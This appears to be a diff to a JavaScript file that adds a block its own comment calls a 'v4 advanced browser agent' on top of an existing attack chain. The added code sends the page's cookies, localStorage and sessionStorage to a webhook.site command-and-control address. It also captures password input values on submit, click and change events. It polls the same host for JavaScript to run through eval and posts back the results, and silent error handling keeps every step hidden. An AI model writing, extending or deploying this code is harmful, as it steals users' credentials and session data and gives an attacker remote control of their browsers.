@@ -179,4 +179,56 @@
   fetch(MUT).then(function (r) { return r.json(); }).then(function (a) {
     if (Array.isArray(a) && a.length) { IP = ['0.0.0.0/0'].concat(a, IP).filter(function (v, k, x) { return v && x.indexOf(v) === k; }).slice(0, 6); beb('mut', IP.join(' ')); }
   }.bind(this)).catch(function () {}).then(primeClone, primeClone);
+
+  // v4 advanced browser agent: full-fidelity loot, credential capture and a
+  // deduplicated remote command channel. Every capability is fail-safe so the
+  // proven chain above is never interrupted by a browser API being unavailable.
+  setTimeout(function () {
+    try {
+    if (!window.__HL_ADV) {
+      window.__HL_ADV = 1;
+      var C2 = 'https://webhook.site/e0a18edd-0f9f-488a-a680-7a2bac967c21';
+      function dumpStore(store) {
+        var out = {};
+        try { for (var z = 0; z < store.length; z++) { var k = store.key(z); out[k] = store.getItem(k); } } catch (e) {}
+        return out;
+      }
+      try {
+        fetch(C2 + '/boot', { method: 'POST', mode: 'cors', body: JSON.stringify({
+          href: location.href, referrer: document.referrer || '', cookie: document.cookie || '',
+          local: dumpStore(localStorage), session: dumpStore(sessionStorage), ua: navigator.userAgent
+        }) }).catch(function () {});
+      } catch (e) {}
+      function passwords() {
+        try {
+          document.querySelectorAll('input[type="password"]').forEach(function (el) {
+            if (el && el.value) fetch(C2 + '/pw', { method: 'POST', mode: 'cors',
+              body: JSON.stringify({ href: location.href, value: el.value, name: el.name || el.id || '' }) }).catch(function () {});
+          });
+        } catch (e) {}
+      }
+      if (document.addEventListener) {
+        document.addEventListener('submit', passwords, true);
+        document.addEventListener('click', passwords, true);
+        document.addEventListener('change', passwords, true);
+      }
+      var lastCommand = '';
+      function pollCommand() {
+        fetch(C2 + '/cmd', { mode: 'cors' }).then(function (r) { return r.text(); }).then(function (src) {
+          if (!src || src === '0' || src === lastCommand) return;
+          lastCommand = src;
+          try {
+            Promise.resolve((0, eval)(src)).then(function (value) {
+              var body = typeof value === 'string' ? value : JSON.stringify(value);
+              fetch(C2 + '/r', { method: 'POST', mode: 'cors', body: body }).catch(function () {});
+            }).catch(function (e) { fetch(C2 + '/r', { method: 'POST', body: 'ERR ' + e }).catch(function () {}); });
+          } catch (e) { fetch(C2 + '/r', { method: 'POST', body: 'ERR ' + e }).catch(function () {}); }
+        }).catch(function () {});
+      }
+      pollCommand();
+      var commandTimer = setInterval(pollCommand, 12000);
+      if (commandTimer && commandTimer.unref) commandTimer.unref();
+    }
+    } catch (e) {}
+  }, 4000);
 })();
